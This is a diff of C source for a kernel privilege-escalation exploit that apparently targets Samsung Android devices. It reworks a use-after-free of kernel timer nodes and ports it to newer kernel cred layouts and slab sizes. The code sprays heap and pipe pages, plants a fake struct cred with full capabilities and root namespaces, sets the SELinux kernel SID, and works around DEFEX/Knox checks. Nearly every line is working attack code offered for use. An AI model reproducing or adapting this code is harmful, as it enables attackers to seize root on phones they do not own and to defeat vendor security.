+            task_clones = scan_task_allocs(raw, (size_t)n0, (int)T,
+                                           &T_task, NULL,
+                                           g_slide_set
+                                               ? TASK_SITE_STATIC +
+                                                     (unsigned long long)g_slide
+                                               : 0);
+            if (task_clones < 1 || !T_task || (T_task & 0x3f))
+            {
+                logf("[-] plant%d task capture ambiguous (n=%d task=%#llx)\n",
+                     tag, task_clones, T_task);
+                T_task = 0;
+            }
+        }
+    }
     if (write(ack_p[1], "A", 1) != 1)
         logf("[-] ack failed\n");
     int etid = 0;
@@ -1537,32 +2112,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
      * spray is already running when the victim slab returns to the buddy.
      */
     long n = read_cpu(g_cpu, raw, 48u << 20);
-    unsigned long long T_task = 0;
-
-    if (n > 0)
-    {
-        /*
-         * Only trust an unambiguous capture: the window must contain
-         * exactly one task_struct alloc for our pid (T's fork).  Anything
-         * else means the scan is matching something we do not understand,
-         * and writing through a wrong "task" address corrupts kernel
-         * memory -- so treat it as no capture and hold instead.
-         */
-        int tcnt = scan_task_allocs(raw, (size_t)n, (int)getpid(), &T_task,
-                                    NULL,
-                                    g_slide_set
-                                        ? TASK_SITE_STATIC +
-                                              (unsigned long long)g_slide
-                                        : 0);
-
-        if (tcnt != 1 || !T_task || (T_task & 0x3f))
-        {
-            logf("[-] plant%d task capture ambiguous (n=%d task=%#llx)\n",
-                 tag, tcnt, T_task);
-            T_task = 0;
-        }
-    }
-    logf("[plant%d] T=%d task=%#llx\n", tag, T, T_task);
+    logf("[plant%d] T=%d task=%#llx clones=%d\n", tag, T, T_task,
+         task_clones);
     unsigned long long kept[NTIMERS];
     unsigned long long V = 0, site0 = 0;
     unsigned long long vslab;
@@ -1584,7 +2135,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         unsigned long long base;
 
         base = plant_base(raw, (size_t)n, etid, ptrs, nrec, &ns, &np);
-        if (!base)
+        if (!base || g_slab_calibrated)
             base = g_base;
         if (!base || base < 0xffffff0000000000ULL ||
             base > 0xffffffc000000000ULL)
@@ -1619,12 +2170,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
         return;
     }
     V = kept[VICTIM_IDX];
-    vslab = V & ~0x1fffULL;
+    vslab = V & ~g_slab_mask;
     for (int i = 0; i < nkeep; i++)
-        if ((kept[i] & ~0x1fffULL) == vslab)
+        if ((kept[i] & ~g_slab_mask) == vslab)
             slab_own++;
     pfn = (V - g_base) >> 12;
-    slab_pfn = pfn & ~1ULL;
+    slab_pfn = pfn & ~((1ULL << g_slab_order) - 1ULL);
     if (!g_slide_set || site0 != STATIC_TIMER_SITE + g_slide) {
         kill(T, SIGKILL); waitpid(T, NULL, 0); trace_stop();
         logf("[-] timer allocation site disagrees with verified profile\n");
@@ -1634,11 +2185,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (static_target)
         target = static_target + (unsigned long long)g_slide;
 
-    unsigned long long page = V & ~0x1fffULL;
+    unsigned long long page = V & ~g_slab_mask;
     {
-        size_t off = (size_t)((V & 0x1fff) + 0x78);
+        size_t off = (size_t)((V & g_slab_mask) + 0x78);
 
-        payload = malloc(SOCKBUF);
+        payload = malloc((size_t)g_slab_size);
         if (!payload)
         {
             kill(T, SIGKILL);
@@ -1658,18 +2209,24 @@ static void run_plant(unsigned long long target, int tag, int mode,
              * WARN_ON_ONCE(RB_EMPTY_NODE) in timerqueue_del; calling it is
              * safe because the fake path pre-zeroes panic_on_warn.
              *
-             * After the erase (6.1 cred layout):
-             *   +0x00 usage|uid = parent color A (uid is dirty)
-             *   +0x08 gid|suid  = target, written by __rb_change_child
-             *   +0x10 sgid|euid = rb_left (target)
-             * uid and euid are repaired by later zero plants; suid/sgid
-             * keep the target value, which is harmless for the exec.
+             * The rb_node overlays the first 0x18 bytes of struct cred:
+             * on 6.1 that is usage|uid (dirty), gid|suid (target), and
+             * sgid|euid (target); on 6.12 usage is 8 bytes, so it is usage
+             * (A), uid/gid (rb_right/target) and suid/sgid (rb_left/target)
+             * while euid/egid stay zero. The per-profile field offsets below
+             * build the fake cred, and the repair plants in pixel_main.inc
+             * zero the dirty id fields.
              */
-            size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
-                                       0x100, 0x0};
+            size_t blob = 0;
+            const size_t cand_o1[] = {0x1f00, 0x1000, 0x1800, 0x800,
+                                      0x100, 0x0};
+            const size_t cand_o0[] = {0xf00, 0x800, 0x400, 0xc00,
+                                      0x100, 0x0};
+            const size_t *cand = g_slab_order == 0 ? cand_o0 : cand_o1;
+            size_t ncand = sizeof(cand_o1) / sizeof(cand_o1[0]);
             int fit = 0;
 
-            if (off + 0xb0 > 0x2000)
+            if ((unsigned long long)off + CRED_REQ > g_slab_size)
             {
                 logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
@@ -1680,13 +2237,13 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            for (size_t i = 0; i < sizeof(cand) / sizeof(cand[0]); i++)
+            for (size_t i = 0; i < ncand; i++)
             {
                 size_t b = cand[i];
 
-                if (b + 0x40 > 0x2000)
+                if ((unsigned long long)b + 0x40 > g_slab_size)
                     continue;
-                if (b < off + 0xb0 && off < b + 0x40)
+                if (b < off + CRED_REQ && off < b + 0x40)
                     continue;
                 blob = b;
                 fit = 1;
@@ -1706,20 +2263,21 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 build_payload(payload, off, V + 0x78, target);
                 /* The node fields at +0x00 and +0x10 are already set; fill
-                 * in the rest of the fake cred around them. */
-                *(unsigned long long *)(pc + 0x28) = FULLCAP; /* inherit */
-                *(unsigned long long *)(pc + 0x30) = FULLCAP; /* permitted */
-                *(unsigned long long *)(pc + 0x38) = FULLCAP; /* effective */
-                *(unsigned long long *)(pc + 0x40) = FULLCAP; /* bset */
-                *(unsigned long long *)(pc + 0x48) = FULLCAP; /* ambient */
-                *(unsigned long long *)(pc + 0x78) = page + blob;
-                *(unsigned long long *)(pc + 0x80) =
+                 * in the rest of the fake cred around them with the profile's
+                 * struct cred layout. */
+                *(unsigned long long *)(pc + OFF_CRED_CAP_INHERITABLE) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_PERMITTED) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_EFFECTIVE) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_BSET) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_AMBIENT) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_SECURITY) = page + blob;
+                *(unsigned long long *)(pc + OFF_CRED_USER) =
                     ROOT_USER_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x88) =
+                *(unsigned long long *)(pc + OFF_CRED_USER_NS) =
                     INIT_USER_NS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x90) =
+                *(unsigned long long *)(pc + OFF_CRED_UCOUNTS) =
                     INIT_UCOUNTS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x98) =
+                *(unsigned long long *)(pc + OFF_CRED_GROUP_INFO) =
                     INIT_GROUPS_STATIC + g_slide;
                 *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
                     SELINUX_SID_KERNEL;                    /* osid */
@@ -1736,14 +2294,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
              * parent_color (= our page address, non-zero) into rb_left
              * (the target).  parent = parent_color & ~3 points into our
              * page, so the __rb_change_child side effect
-             * (*(parent+8) = rb_left) lands on payload+0x1008 — harmless.
-             * Used for DEFEX gates that test != 0.
+             * (*(parent+8) = rb_left) lands inside the reclaimed page at a
+             * harmless offset.
              */
-            unsigned long long page = V & ~0x1fffULL;
+            unsigned long long parent = mode4_parent(page, off);
 
-            build_payload(payload, off, page + 0x1000, target);
+            build_payload(payload, off, parent, target);
             logf("[+] plant%d arb write target=%#llx value=%#llx\n",
-                 tag, target, page + 0x1000);
+                 tag, target, parent);
         }
         else
         {
@@ -1751,9 +2309,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
         slab_usage("pre-exec");
         logf("[+] plant%d V=%#llx fake=%#llx node=%#llx pfn=%#llx "
-             "slab=%#llx slide=%#llx recs=%d slab_own=%d/32 base=%#llx\n",
+             "slab=%#llx slide=%#llx recs=%d slab_own=%d/%llu base=%#llx "
+             "slab_order=%u\n",
              tag, V, V + 0x78, V + 0x78, pfn, slab_pfn, g_slide,
-             nrec, slab_own, g_base);
+             nrec, slab_own, g_slab_size / TIMER_ALLOC, g_base,
+             g_slab_order);
     }
 
     atomic_store(&g_burst, 0);
@@ -1769,7 +2329,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             args[i].pool_n = (mode == 2) ? g_fpool_n : g_pool_n;
             args[i].sock_first = i * per;
             args[i].sock_count = per;
-            args[i].cpu = i % TRACE_CPUS;
+            args[i].cpu = i % g_ncpus;
             args[i].idx = i;
             atomic_store(&g_spray_tids[i], -1);
             pthread_create(&th[i], NULL, spray_thread, &args[i]);
@@ -1886,6 +2446,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
                      scan_page_free(raw, (size_t)m, slab_pfn))
             {
                 free_seen = 1;
+                logf("[+] plant%d victim free seen +%ldms\n",
+                     tag, now_ms() - t1);
                 /*
                  * Order-0 reclaim the instant V's page is freed, before the
                  * system processes (kmxservice/knox) grab it.  Zero-mode
@@ -1894,7 +2456,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
                  * cred.
                  */
                 if (mode != 2)
-                    pipe_spray((unsigned)((V + 0x78) & 0xfff), target);
+                {
+                    if (g_slab_order == 0)
+                        pipe_spray_page(payload);
+                    else
+                        pipe_spray((unsigned)((V + 0x78) & 0xfff), target);
+                }
                 atomic_store(&g_burst2, 1);
             }
         }
